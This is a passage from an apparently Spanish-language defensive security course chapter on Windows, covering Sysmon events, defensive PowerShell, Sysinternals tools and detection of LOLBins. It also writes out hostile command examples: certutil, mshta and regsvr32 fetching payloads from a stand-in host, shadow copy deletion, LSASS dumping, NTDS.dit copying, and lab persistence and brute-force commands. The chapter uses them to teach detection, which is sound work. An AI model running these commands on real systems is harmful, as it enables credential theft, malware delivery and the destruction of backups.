+<figure><img src="capturas/gui-visor-eventos-4625.png" alt="Visor de eventos mostrando fallos 4625" loading="lazy"><figcaption class="pie">Visor de eventos mostrando fallos 4625</figcaption></figure>
+<hr>
+<h2 id="95-sysmon-en-profundidad">9.5 Sysmon en profundidad</h2>
+<p>Sysmon (instalado en el capítulo 6) genera eventos mucho más ricos que el registro de seguridad nativo:</p>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>ID Sysmon</th>
+<th>Evento</th>
+<th>Uso</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>1</strong></td>
+<td>Creación de proceso (con <strong>línea de comandos, hashes, padre, usuario, GUID</strong>)</td>
+<td>El evento más valioso</td>
+</tr>
+<tr>
+<td><strong>3</strong></td>
+<td>Conexión de red (proceso → IP:puerto)</td>
+<td>C2, movimiento lateral</td>
+</tr>
+<tr>
+<td><strong>5</strong></td>
+<td>Proceso terminado</td>
+<td></td>
+</tr>
+<tr>
+<td><strong>6</strong></td>
+<td>Driver cargado</td>
+<td>BYOVD, rootkits</td>
+</tr>
+<tr>
+<td><strong>7</strong></td>
+<td>Imagen (DLL) cargada</td>
+<td><em>DLL hijacking/sideloading</em></td>
+</tr>
+<tr>
+<td><strong>8</strong></td>
+<td><code>CreateRemoteThread</code></td>
+<td><strong>Inyección</strong> de código</td>
+</tr>
+<tr>
+<td><strong>10</strong></td>
+<td>Acceso a proceso (<strong>ProcessAccess</strong>)</td>
+<td>Acceso a <strong>lsass.exe</strong> → robo de credenciales</td>
+</tr>
+<tr>
+<td><strong>11</strong></td>
+<td>Fichero creado</td>
+<td>Descargas, <em>droppers</em>, notas de rescate</td>
+</tr>
+<tr>
+<td><strong>12/13/14</strong></td>
+<td>Registro: clave creada/borrada, valor modificado, renombrado</td>
+<td>Persistencia</td>
+</tr>
+<tr>
+<td><strong>15</strong></td>
+<td>Flujo de datos alternativo creado (<code>Zone.Identifier</code>)</td>
+<td>Descargas de Internet</td>
+</tr>
+<tr>
+<td><strong>17/18</strong></td>
+<td>Tuberías con nombre (<em>named pipes</em>) creada / conectada</td>
+<td>Cobalt Strike y otros C2 usan <em>pipes</em> característicos</td>
+</tr>
+<tr>
+<td><strong>19/20/21</strong></td>
+<td>Suscripciones WMI</td>
+<td>Persistencia WMI</td>
+</tr>
+<tr>
+<td><strong>22</strong></td>
+<td><strong>Consulta DNS</strong> (proceso → dominio)</td>
+<td>C2, DGA</td>
+</tr>
+<tr>
+<td><strong>23 / 26</strong></td>
+<td>Fichero borrado (archivado / registrado)</td>
+<td>Antiforense</td>
+</tr>
+<tr>
+<td><strong>25</strong></td>
+<td>Manipulación de proceso (<em>hollowing</em>, <em>herpaderping</em>)</td>
+<td>Evasión</td>
+</tr>
+<tr>
+<td><strong>27/28</strong></td>
+<td>Bloqueo de ejecutables / <em>shredding</em></td>
+<td>Prevención</td>
+</tr>
+<tr>
+<td><strong>29</strong></td>
+<td>Detección de ejecutable creado</td>
+<td></td>
+</tr>
+</tbody></table></div>
+<p>Ejemplo de evento Sysmon 1 (simplificado):</p>
+<pre><code class="hljs lang-xml"><span class="hljs-tag">&lt;<span class="hljs-name">EventID</span>&gt;</span>1<span class="hljs-tag">&lt;/<span class="hljs-name">EventID</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">Data</span> <span class="hljs-attr">Name</span>=<span class="hljs-string">&quot;UtcTime&quot;</span>&gt;</span>2026-12-07 10:22:04.913<span class="hljs-tag">&lt;/<span class="hljs-name">Data</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">Data</span> <span class="hljs-attr">Name</span>=<span class="hljs-string">&quot;Image&quot;</span>&gt;</span>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe<span class="hljs-tag">&lt;/<span class="hljs-name">Data</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">Data</span> <span class="hljs-attr">Name</span>=<span class="hljs-string">&quot;CommandLine&quot;</span>&gt;</span>powershell.exe -NoP -W Hidden -enc SQBFAFgAIAAoAE4A...<span class="hljs-tag">&lt;/<span class="hljs-name">Data</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">Data</span> <span class="hljs-attr">Name</span>=<span class="hljs-string">&quot;User&quot;</span>&gt;</span>EMPRESA\agarcia<span class="hljs-tag">&lt;/<span class="hljs-name">Data</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">Data</span> <span class="hljs-attr">Name</span>=<span class="hljs-string">&quot;IntegrityLevel&quot;</span>&gt;</span>Medium<span class="hljs-tag">&lt;/<span class="hljs-name">Data</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">Data</span> <span class="hljs-attr">Name</span>=<span class="hljs-string">&quot;Hashes&quot;</span>&gt;</span>SHA256=9785001B0DCF755EDDB8AF294A373C0B87B2498660F724E76C4D53F9C217C7A3<span class="hljs-tag">&lt;/<span class="hljs-name">Data</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">Data</span> <span class="hljs-attr">Name</span>=<span class="hljs-string">&quot;ParentImage&quot;</span>&gt;</span>C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE<span class="hljs-tag">&lt;/<span class="hljs-name">Data</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">Data</span> <span class="hljs-attr">Name</span>=<span class="hljs-string">&quot;ParentCommandLine&quot;</span>&gt;</span>&quot;WINWORD.EXE&quot; /n &quot;C:\Users\agarcia\Downloads\Factura_8812.docm&quot;<span class="hljs-tag">&lt;/<span class="hljs-name">Data</span>&gt;</span></code></pre>
+<p>Con un solo evento sabes: <strong>quién</strong> (agarcia), <strong>qué</strong> (PowerShell oculto con comando codificado), <strong>desde dónde</strong> (Word abriendo un <code>.docm</code> descargado). Es un incidente de libro.</p>
+<hr>
+<h2 id="96-powershell-para-defensores">9.6 PowerShell para defensores</h2>
+<p>PowerShell es el lenguaje de administración de Windows (y, en su versión 7, multiplataforma). Trabaja con <strong>objetos</strong>, no con texto, lo que lo hace muy potente.</p>
+<h3 id="lo-basico">Lo básico</h3>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Concepto</th>
+<th>Ejemplo</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Cmdlets <em>Verbo-Sustantivo</em></td>
+<td><code>Get-Process</code>, <code>Stop-Service</code>, <code>New-LocalUser</code></td>
+</tr>
+<tr>
+<td>Ayuda</td>
+<td><code>Get-Help Get-WinEvent -Examples</code>, <code>Get-Command *event*</code></td>
+</tr>
+<tr>
+<td>Tubería de objetos</td>
+<td><code>Get-Process | Where-Object CPU -gt 100 | Sort-Object CPU -Descending</code></td>
+</tr>
+<tr>
+<td>Seleccionar propiedades</td>
+<td><code>Select-Object Name,Id,Path</code></td>
+</tr>
+<tr>
+<td>Formatos</td>
+<td><code>Format-Table -AutoSize</code>, <code>Format-List *</code>, <code>Export-Csv</code>, <code>ConvertTo-Json</code>, <code>Out-GridView</code></td>
+</tr>
+<tr>
+<td>Variables</td>
+<td><code>$procs = Get-Process</code></td>
+</tr>
+<tr>
+<td>Alias</td>
+<td><code>ls</code> = <code>Get-ChildItem</code>, <code>ps</code> = <code>Get-Process</code>, <code>?</code> = <code>Where-Object</code>, <code>%</code> = <code>ForEach-Object</code></td>
+</tr>
+</tbody></table></div>
+<h3 id="comandos-defensivos-esenciales">Comandos defensivos esenciales</h3>
+<pre><code class="hljs lang-powershell"><span class="hljs-comment"># --- Procesos con ruta, línea de comandos y padre</span>
+<span class="hljs-built_in">Get-CimInstance</span> Win32_Process |
+  <span class="hljs-built_in">Select-Object</span> ProcessId, ParentProcessId, Name, ExecutablePath, CommandLine |
+  <span class="hljs-built_in">Sort-Object</span> ProcessId | <span class="hljs-built_in">Format-Table</span> <span class="hljs-literal">-AutoSize</span>
+
+<span class="hljs-comment"># --- Procesos cuya ruta NO está en Windows ni Program Files</span>
+<span class="hljs-built_in">Get-Process</span> | <span class="hljs-built_in">Where-Object</span> { <span class="hljs-variable">$_</span>.Path <span class="hljs-operator">-and</span> <span class="hljs-variable">$_</span>.Path <span class="hljs-operator">-notmatch</span> <span class="hljs-string">&#x27;^C:\\(Windows|Program Files)&#x27;</span> } |
+  <span class="hljs-built_in">Select-Object</span> Name, Id, Path
+
+<span class="hljs-comment"># --- Firma digital de los ejecutables en ejecución</span>
+<span class="hljs-built_in">Get-Process</span> | <span class="hljs-built_in">Where-Object</span> Path | <span class="hljs-built_in">ForEach-Object</span> {
+  <span class="hljs-variable">$s</span> = <span class="hljs-built_in">Get-AuthenticodeSignature</span> <span class="hljs-variable">$_</span>.Path
+  [<span class="hljs-type">pscustomobject</span>]<span class="hljs-selector-tag">@</span>{Name=<span class="hljs-variable">$_</span>.Name; Path=<span class="hljs-variable">$_</span>.Path; Firma=<span class="hljs-variable">$s</span>.Status; Firmante=<span class="hljs-variable">$s</span>.SignerCertificate.Subject}
+} | <span class="hljs-built_in">Where-Object</span> Firma <span class="hljs-operator">-ne</span> <span class="hljs-string">&#x27;Valid&#x27;</span>
+
+<span class="hljs-comment"># --- Conexiones de red con el proceso</span>
+<span class="hljs-built_in">Get-NetTCPConnection</span> <span class="hljs-literal">-State</span> Established |
+  <span class="hljs-built_in">Select-Object</span> LocalAddress,LocalPort,RemoteAddress,RemotePort,OwningProcess,
+    <span class="hljs-selector-tag">@</span>{n=<span class="hljs-string">&#x27;Proceso&#x27;</span>;e={(<span class="hljs-built_in">Get-Process</span> <span class="hljs-literal">-Id</span> <span class="hljs-variable">$_</span>.OwningProcess).Name}}
+
+<span class="hljs-comment"># --- Servicios: ruta del binario y cuenta</span>
+<span class="hljs-built_in">Get-CimInstance</span> Win32_Service | <span class="hljs-built_in">Select-Object</span> Name, State, StartMode, StartName, PathName |
+  <span class="hljs-built_in">Where-Object</span> PathName <span class="hljs-operator">-notmatch</span> <span class="hljs-string">&#x27;C:\\Windows\\system32\\svchost.exe&#x27;</span>
+
+<span class="hljs-comment"># --- Tareas programadas que no son de Microsoft</span>
+<span class="hljs-built_in">Get-ScheduledTask</span> | <span class="hljs-built_in">Where-Object</span> TaskPath <span class="hljs-operator">-notlike</span> <span class="hljs-string">&#x27;\Microsoft\*&#x27;</span> |
+  <span class="hljs-built_in">Select-Object</span> TaskName, TaskPath, State, <span class="hljs-selector-tag">@</span>{n=<span class="hljs-string">&#x27;Accion&#x27;</span>;e={<span class="hljs-variable">$_</span>.Actions.Execute + <span class="hljs-string">&#x27; &#x27;</span> + <span class="hljs-variable">$_</span>.Actions.Arguments}}
+
+<span class="hljs-comment"># --- Suscripciones WMI persistentes (técnica T1546.003)</span>
+<span class="hljs-built_in">Get-CimInstance</span> <span class="hljs-literal">-Namespace</span> root\subscription <span class="hljs-literal">-ClassName</span> __EventFilter
+<span class="hljs-built_in">Get-CimInstance</span> <span class="hljs-literal">-Namespace</span> root\subscription <span class="hljs-literal">-ClassName</span> CommandLineEventConsumer
+<span class="hljs-built_in">Get-CimInstance</span> <span class="hljs-literal">-Namespace</span> root\subscription <span class="hljs-literal">-ClassName</span> __FilterToConsumerBinding
+
+<span class="hljs-comment"># --- Usuarios y administradores locales</span>
+<span class="hljs-built_in">Get-LocalUser</span> | <span class="hljs-built_in">Select</span> Name, Enabled, LastLogon, PasswordLastSet
+<span class="hljs-built_in">Get-LocalGroupMember</span> <span class="hljs-literal">-Group</span> Administrators
+
+<span class="hljs-comment"># --- Ficheros creados en las últimas 24 h en carpetas de usuario</span>
+<span class="hljs-built_in">Get-ChildItem</span> C:\Users\*\AppData, C:\Users\*\Downloads, C:\ProgramData <span class="hljs-literal">-Recurse</span> <span class="hljs-operator">-File</span> <span class="hljs-literal">-ErrorAction</span> SilentlyContinue |
+  <span class="hljs-built_in">Where-Object</span> CreationTime <span class="hljs-operator">-gt</span> (<span class="hljs-built_in">Get-Date</span>).AddDays(<span class="hljs-literal">-1</span>) | <span class="hljs-built_in">Select</span> FullName, CreationTime, Length
+
+<span class="hljs-comment"># --- Hash de un fichero</span>
+<span class="hljs-built_in">Get-FileHash</span> C:\Users\Public\update.exe <span class="hljs-literal">-Algorithm</span> SHA256</code></pre>
+<h3 id="consultar-eventos-con-get-winevent">Consultar eventos con Get-WinEvent</h3>
+<pre><code class="hljs lang-powershell"><span class="hljs-comment"># Últimos 20 fallos de inicio de sesión</span>
+<span class="hljs-built_in">Get-WinEvent</span> <span class="hljs-literal">-FilterHashtable</span> <span class="hljs-selector-tag">@</span>{LogName=<span class="hljs-string">&#x27;Security&#x27;</span>; Id=<span class="hljs-number">4625</span>} <span class="hljs-literal">-MaxEvents</span> <span class="hljs-number">20</span>
+
+<span class="hljs-comment"># Fallos de las últimas 24 h, agrupados por cuenta e IP de origen</span>
+<span class="hljs-built_in">Get-WinEvent</span> <span class="hljs-literal">-FilterHashtable</span> <span class="hljs-selector-tag">@</span>{LogName=<span class="hljs-string">&#x27;Security&#x27;</span>; Id=<span class="hljs-number">4625</span>; StartTime=(<span class="hljs-built_in">Get-Date</span>).AddDays(<span class="hljs-literal">-1</span>)} |
+  <span class="hljs-built_in">ForEach-Object</span> {
+    <span class="hljs-variable">$x</span> = [<span class="hljs-built_in">xml</span>]<span class="hljs-variable">$_</span>.ToXml()
+    [<span class="hljs-type">pscustomobject</span>]<span class="hljs-selector-tag">@</span>{
+      Hora   = <span class="hljs-variable">$_</span>.TimeCreated
+      Cuenta = (<span class="hljs-variable">$x</span>.Event.EventData.Data | ? Name <span class="hljs-operator">-eq</span> <span class="hljs-string">&#x27;TargetUserName&#x27;</span>).<span class="hljs-string">&#x27;#text&#x27;</span>
+      IP     = (<span class="hljs-variable">$x</span>.Event.EventData.Data | ? Name <span class="hljs-operator">-eq</span> <span class="hljs-string">&#x27;IpAddress&#x27;</span>).<span class="hljs-string">&#x27;#text&#x27;</span>
+      Tipo   = (<span class="hljs-variable">$x</span>.Event.EventData.Data | ? Name <span class="hljs-operator">-eq</span> <span class="hljs-string">&#x27;LogonType&#x27;</span>).<span class="hljs-string">&#x27;#text&#x27;</span>
+      Estado = (<span class="hljs-variable">$x</span>.Event.EventData.Data | ? Name <span class="hljs-operator">-eq</span> <span class="hljs-string">&#x27;SubStatus&#x27;</span>).<span class="hljs-string">&#x27;#text&#x27;</span>
+    }
+  } | <span class="hljs-built_in">Group-Object</span> Cuenta, IP | <span class="hljs-built_in">Sort-Object</span> Count <span class="hljs-literal">-Descending</span> | <span class="hljs-built_in">Select-Object</span> Count, Name
+
+<span class="hljs-comment"># Inicios de sesión RDP (4624 tipo 10)</span>
+<span class="hljs-built_in">Get-WinEvent</span> <span class="hljs-literal">-FilterHashtable</span> <span class="hljs-selector-tag">@</span>{LogName=<span class="hljs-string">&#x27;Security&#x27;</span>; Id=<span class="hljs-number">4624</span>} |
+  <span class="hljs-built_in">Where-Object</span> { <span class="hljs-variable">$_</span>.Properties[<span class="hljs-number">8</span>].Value <span class="hljs-operator">-eq</span> <span class="hljs-number">10</span> } |
+  <span class="hljs-built_in">Select-Object</span> TimeCreated, <span class="hljs-selector-tag">@</span>{n=<span class="hljs-string">&#x27;Usuario&#x27;</span>;e={<span class="hljs-variable">$_</span>.Properties[<span class="hljs-number">5</span>].Value}}, <span class="hljs-selector-tag">@</span>{n=<span class="hljs-string">&#x27;IP&#x27;</span>;e={<span class="hljs-variable">$_</span>.Properties[<span class="hljs-number">18</span>].Value}}
+
+<span class="hljs-comment"># Sysmon: procesos hijos de Office</span>
+<span class="hljs-built_in">Get-WinEvent</span> <span class="hljs-literal">-FilterHashtable</span> <span class="hljs-selector-tag">@</span>{LogName=<span class="hljs-string">&#x27;Microsoft-Windows-Sysmon/Operational&#x27;</span>; Id=<span class="hljs-number">1</span>} |
+  <span class="hljs-built_in">Where-Object</span> { <span class="hljs-variable">$_</span>.Message <span class="hljs-operator">-match</span> <span class="hljs-string">&#x27;ParentImage: .*\\(WINWORD|EXCEL|POWERPNT|OUTLOOK)\.EXE&#x27;</span> } |
+  <span class="hljs-built_in">Select-Object</span> TimeCreated, Message
+
+<span class="hljs-comment"># Bloques de PowerShell sospechosos</span>
+<span class="hljs-built_in">Get-WinEvent</span> <span class="hljs-literal">-FilterHashtable</span> <span class="hljs-selector-tag">@</span>{LogName=<span class="hljs-string">&#x27;Microsoft-Windows-PowerShell/Operational&#x27;</span>; Id=<span class="hljs-number">4104</span>} |
+  <span class="hljs-built_in">Where-Object</span> { <span class="hljs-variable">$_</span>.Message <span class="hljs-operator">-match</span> <span class="hljs-string">&#x27;DownloadString|IEX|FromBase64String|Invoke-Mimikatz|AmsiUtils&#x27;</span> } |
+  <span class="hljs-built_in">Select-Object</span> TimeCreated, <span class="hljs-selector-tag">@</span>{n=<span class="hljs-string">&#x27;Script&#x27;</span>;e={<span class="hljs-variable">$_</span>.Message.Substring(<span class="hljs-number">0</span>,[<span class="hljs-type">Math</span>]::Min(<span class="hljs-number">300</span>,<span class="hljs-variable">$_</span>.Message.Length))}}
+
+<span class="hljs-comment"># ¿Alguien ha borrado el registro de seguridad?</span>
+<span class="hljs-built_in">Get-WinEvent</span> <span class="hljs-literal">-FilterHashtable</span> <span class="hljs-selector-tag">@</span>{LogName=<span class="hljs-string">&#x27;Security&#x27;</span>; Id=<span class="hljs-number">1102</span>} <span class="hljs-literal">-ErrorAction</span> SilentlyContinue</code></pre>
+<figure><img src="capturas/ps-4625-agrupado.svg" alt="Agrupando fallos 4625 con PowerShell" loading="lazy"><figcaption class="pie">Agrupando fallos 4625 con PowerShell</figcaption></figure>
+<blockquote class="analogia">
+<p>💡 <strong>XPath</strong> permite filtros aún más precisos (y es lo que usan las suscripciones de reenvío de eventos):</p>
+<pre><code class="hljs lang-powershell"><span class="hljs-built_in">Get-WinEvent</span> <span class="hljs-literal">-LogName</span> Security <span class="hljs-literal">-FilterXPath</span> <span class="hljs-string">&quot;*[System[EventID=4624] and EventData[Data[@Name=&#x27;LogonType&#x27;]=&#x27;10&#x27;]]&quot;</span></code></pre>
+</blockquote>
+<h3 id="powershell-y-seguridad">PowerShell y seguridad</h3>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Mecanismo</th>
+<th>Qué hace</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Execution Policy</strong></td>
+<td>Restringe la ejecución de scripts. <strong>No es una medida de seguridad</strong> (se salta con <code>-ExecutionPolicy Bypass</code>); es una protección contra errores</td>
+</tr>
+<tr>
+<td><strong>Script Block Logging (4104)</strong></td>
+<td>Registra el código ejecutado, incluso tras desofuscar. <strong>Imprescindible</strong></td>
+</tr>
+<tr>
+<td><strong>Module Logging (4103)</strong> y <strong>Transcription</strong></td>
+<td>Registran el <em>pipeline</em> y toda la sesión en ficheros de texto</td>
+</tr>
+<tr>
+<td><strong>AMSI</strong> (<em>Antimalware Scan Interface</em>)</td>
+<td>Permite al antivirus inspeccionar scripts (PowerShell, VBScript, JScript, macros de Office) <strong>justo antes de ejecutarse</strong>, ya desofuscados</td>
+</tr>
+<tr>
+<td><strong>Constrained Language Mode</strong></td>
+<td>Limita las funciones peligrosas del lenguaje; se activa con <strong>WDAC/AppLocker</strong> (cap. 10)</td>
+</tr>
+<tr>
+<td><strong>PowerShell v2</strong></td>
+<td>Versión antigua sin AMSI ni registro de bloques: <strong>desinstálala</strong> (atacantes usan <code>powershell -version 2</code> para evadir)</td>
+</tr>
+<tr>
+<td><strong>JEA</strong> (<em>Just Enough Administration</em>)</td>
+<td>Puntos de conexión remotos que permiten solo comandos concretos</td>
+</tr>
+</tbody></table></div>
+<hr>
+<h2 id="97-sysinternals-la-caja-de-herramientas-del-analista">9.7 Sysinternals: la caja de herramientas del analista</h2>
+<p><strong>Sysinternals</strong> (Mark Russinovich, Microsoft) es un conjunto gratuito de herramientas avanzadas. Descárgalas de <a href="https://learn.microsoft.com/sysinternals">https://learn.microsoft.com/sysinternals</a> o úsalas directamente desde <code>\\live.sysinternals.com\tools</code>.</p>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Herramienta</th>
+<th>Para qué</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Process Explorer</strong></td>
+<td>Administrador de tareas avanzado: árbol de procesos, DLLs, <em>handles</em>, firmas, VirusTotal, cadenas en memoria</td>
+</tr>
+<tr>
+<td><strong>Autoruns</strong></td>
+<td><strong>Todos</strong> los puntos de autoarranque (persistencia); oculta lo firmado por Microsoft; compara con una línea base</td>
+</tr>
+<tr>
+<td><strong>Process Monitor (Procmon)</strong></td>
+<td>Registra en tiempo real accesos a ficheros, registro, red y procesos (ideal para entender qué hace un programa)</td>
+</tr>
+<tr>
+<td><strong>TCPView</strong></td>
+<td>Conexiones de red en tiempo real con su proceso</td>
+</tr>
+<tr>
+<td><strong>Sigcheck</strong></td>
+<td>Verifica firmas y consulta VirusTotal; lista ficheros sin firmar</td>
+</tr>
+<tr>
+<td><strong>Sysmon</strong></td>
+<td>Telemetría avanzada (sección 9.5)</td>
+</tr>
+<tr>
+<td><strong>PsExec</strong></td>
+<td>Ejecución remota (¡también la usan los atacantes para movimiento lateral!)</td>
+</tr>
+<tr>
+<td><strong>Strings</strong></td>
+<td>Extrae cadenas de texto de binarios</td>
+</tr>
+<tr>
+<td><strong>AccessChk</strong></td>
+<td>Permisos efectivos sobre ficheros, servicios, registro</td>
+</tr>
+<tr>
+<td><strong>ProcDump</strong></td>
+<td>Volcados de memoria de procesos (y los atacantes lo usan contra LSASS)</td>
+</tr>
+<tr>
+<td><strong>Handle</strong>, <strong>ListDLLs</strong>, <strong>LogonSessions</strong>, <strong>PsLoggedOn</strong></td>
+<td>Investigación</td>
+</tr>
+</tbody></table></div>
+<figure><img src="capturas/gui-process-explorer.png" alt="Process Explorer con un proceso sospechoso resaltado" loading="lazy"><figcaption class="pie">Process Explorer con un proceso sospechoso resaltado</figcaption></figure>
+<pre><code class="hljs lang-powershell"><span class="hljs-comment"># Autoruns en línea de comandos: todos los autoarranques, verificando firmas, en CSV</span>
+<span class="hljs-built_in">PS</span> C:\Tools&gt; .\autorunsc64.exe <span class="hljs-literal">-accepteula</span> <span class="hljs-literal">-a</span> * <span class="hljs-literal">-c</span> <span class="hljs-literal">-h</span> <span class="hljs-literal">-s</span> <span class="hljs-literal">-m</span> &gt; autoruns.csv
+<span class="hljs-comment"># Ficheros sin firmar en System32 (no debería haber casi ninguno)</span>
+<span class="hljs-built_in">PS</span> C:\Tools&gt; .\sigcheck64.exe <span class="hljs-literal">-accepteula</span> <span class="hljs-literal">-u</span> <span class="hljs-literal">-e</span> C:\Windows\System32</code></pre>
+<hr>
+<h2 id="98-lolbins-el-atacante-usa-tus-herramientas">9.8 LOLBins: el atacante usa tus herramientas</h2>
+<p>Los <strong>LOLBins</strong> (<em>Living Off the Land Binaries</em>) son programas legítimos de Windows, firmados por Microsoft, que los atacantes usan para descargar, ejecutar o esconder código sin traer herramientas propias (más difícil de detectar por antivirus tradicional). El proyecto <strong>LOLBAS</strong> (<a href="https://lolbas-project.github.io">https://lolbas-project.github.io</a>) los cataloga.</p>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Binario</th>
+<th>Uso legítimo</th>
+<th>Abuso típico</th>
+<th>Ejemplo de comando malicioso</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>powershell.exe</code></td>
+<td>Administración</td>
+<td>Todo</td>
+<td><code>powershell -enc ...</code></td>
+</tr>
+<tr>
+<td><code>certutil.exe</code></td>
+<td>Gestión de certificados</td>
+<td><strong>Descargar</strong> y decodificar ficheros</td>
+<td><code>certutil -urlcache -split -f http://x/a.exe a.exe</code></td>
+</tr>
+<tr>
+<td><code>bitsadmin.exe</code></td>
+<td>Transferencias BITS</td>
+<td>Descargas persistentes</td>
+<td><code>bitsadmin /transfer j /download /priority high http://x/a.exe C:\a.exe</code></td>
+</tr>
+<tr>
+<td><code>mshta.exe</code></td>
+<td>Aplicaciones HTA</td>
+<td>Ejecutar scripts remotos</td>
+<td><code>mshta http://x/a.hta</code></td>
+</tr>
+<tr>
+<td><code>rundll32.exe</code></td>
+<td>Ejecutar funciones de DLL</td>
+<td>Ejecutar DLL maliciosas</td>
+<td><code>rundll32.exe C:\Users\Public\a.dll,Start</code></td>
+</tr>
+<tr>
+<td><code>regsvr32.exe</code></td>
+<td>Registrar DLL</td>
+<td>Ejecutar scriptlets remotos (<em>Squiblydoo</em>)</td>
+<td><code>regsvr32 /s /n /u /i:http://x/a.sct scrobj.dll</code></td>
+</tr>
+<tr>
+<td><code>wmic.exe</code></td>
+<td>Consultas WMI (obsoleto)</td>
+<td>Ejecución remota, reconocimiento</td>
+<td><code>wmic /node:10.10.0.20 process call create &quot;cmd /c ...&quot;</code></td>
+</tr>
+<tr>
+<td><code>msiexec.exe</code></td>
+<td>Instalar MSI</td>
+<td>Instalar MSI remotos</td>
+<td><code>msiexec /q /i http://x/a.msi</code></td>
+</tr>
+<tr>
+<td><code>schtasks.exe</code></td>
+<td>Tareas</td>
+<td>Persistencia</td>
+<td><code>schtasks /create /tn Update /tr C:\a.exe /sc onlogon</code></td>
+</tr>
+<tr>
+<td><code>vssadmin.exe</code> / <code>wmic shadowcopy</code></td>
+<td>Instantáneas de volumen</td>
+<td><strong>Borrar copias</strong> antes del ransomware</td>
+<td><code>vssadmin delete shadows /all /quiet</code></td>
+</tr>
+<tr>
+<td><code>wbadmin.exe</code>, <code>bcdedit.exe</code></td>
+<td>Copias / arranque</td>
+<td>Desactivar recuperación</td>
+<td><code>bcdedit /set {default} recoveryenabled no</code></td>
+</tr>
+<tr>
+<td><code>ntdsutil.exe</code></td>
+<td>Mantenimiento de AD</td>
+<td><strong>Copiar NTDS.dit</strong></td>
+<td><code>ntdsutil &quot;ac i ntds&quot; &quot;ifm&quot; &quot;create full C:\x&quot; q q</code></td>
+</tr>
+<tr>
+<td><code>comsvcs.dll</code> (con rundll32)</td>
+<td>Componentes COM+</td>
+<td><strong>Volcar LSASS</strong></td>
+<td><code>rundll32 comsvcs.dll, MiniDump &lt;PID&gt; C:\x.dmp full</code></td>
+</tr>
+<tr>
+<td><code>nltest.exe</code>, <code>net.exe</code>, <code>whoami</code>, <code>ipconfig</code>, <code>systeminfo</code></td>
+<td>Diagnóstico</td>
+<td><strong>Reconocimiento</strong></td>
+<td><code>nltest /domain_trusts</code>, <code>net group &quot;domain admins&quot; /domain</code></td>
+</tr>
+</tbody></table></div>
+<blockquote class="deteccion">
+<p>🔍 <strong>Detección.</strong> Para LOLBins no sirve «bloquear el fichero» (son del sistema). Se detecta el <strong>contexto</strong>: línea de comandos (URLs en <code>certutil</code>, <code>-enc</code> en PowerShell, <code>delete shadows</code>), proceso padre (Word → <code>mshta</code>), conexiones de red de binarios que normalmente no navegan (<code>rundll32</code>, <code>regsvr32</code>), y <strong>ráfagas de reconocimiento</strong> (<code>whoami</code>, <code>net group</code>, <code>nltest</code> seguidos en pocos segundos). Lo veremos con reglas Sigma en el capítulo 26.</p>
+</blockquote>
+<hr>
+<h2 id="99-practica-integrada">9.9 Práctica integrada</h2>
+<blockquote class="practica">
+<p>🧪 <strong>Práctica 9.1 — Línea base de procesos.</strong> En WS01, abre Process Explorer, guarda una captura del árbol de procesos «limpio» y comprueba con la tabla 9.1 que cada proceso del sistema tiene el padre, la ruta y el número de instancias correctos. Activa la columna <em>Verified Signer</em> y <em>VirusTotal</em>.</p>
+</blockquote>
+<blockquote class="practica">
+<p>🧪 <strong>Práctica 9.2 — Caza de persistencia.</strong></p>
+<ol>
+<li>Crea persistencia «de ataque» en WS01 (como usuario normal):<pre><code class="hljs lang-powershell"><span class="hljs-built_in">New-ItemProperty</span> <span class="hljs-literal">-Path</span> HKCU:\Software\Microsoft\Windows\CurrentVersion\Run <span class="hljs-literal">-Name</span> <span class="hljs-string">&quot;OneDriveUpdate&quot;</span> <span class="hljs-literal">-Value</span> <span class="hljs-string">&quot;C:\Users\Public\upd.exe&quot;</span>
+schtasks /create /tn <span class="hljs-string">&quot;GoogleUpdateTaskUserX&quot;</span> /tr <span class="hljs-string">&quot;powershell -w hidden -c calc&quot;</span> /<span class="hljs-built_in">sc</span> onlogon</code></pre>
+</li>
+<li>Detéctala con <strong>Autoruns</strong> (ojo: ¿qué columnas delatan la entrada falsa?) y con los comandos de la sección 9.6.</li>
+<li>Busca los eventos generados: Sysmon 13 (registro) y 4698 (tarea creada). ¿Aparecieron en Wazuh?</li>
+<li>Limpia ambas entradas.</li>
+</ol>
+</blockquote>
+<blockquote class="practica">
+<p>🧪 <strong>Práctica 9.3 — Analiza la fuerza bruta.</strong> Desde ATK01, lanza intentos de login SMB fallidos contra WS01 (p. ej., con <code>nxc smb 10.10.0.21 -u agarcia -p lista.txt</code> en tu laboratorio). Después, en WS01, usa el script de agrupación de 4625: ¿qué <em>SubStatus</em> aparece? ¿Qué <em>Logon Type</em>? Si añades un usuario inexistente, ¿cambia el código?</p>
+</blockquote>
+<h2 id="resumen">Resumen</h2>
+<ul>
+<li><strong>Conoce lo normal</strong>: <code>services.exe</code> (1, padre wininit), <code>lsass.exe</code> (1, padre wininit), <code>svchost.exe</code> (padre services.exe), rutas en <code>System32</code>.</li>
+<li><strong>SID</strong>, <strong>tokens</strong>, <strong>privilegios</strong> (<code>SeDebug</code>, <code>SeImpersonate</code>) y <strong>niveles de integridad</strong>; UAC no es un límite de seguridad.</li>
+<li>El <strong>Registro</strong> guarda configuración, persistencia (<code>Run</code>, <code>Winlogon</code>, <code>Services</code>, <code>IFEO</code>, COM) y artefactos forenses.</li>
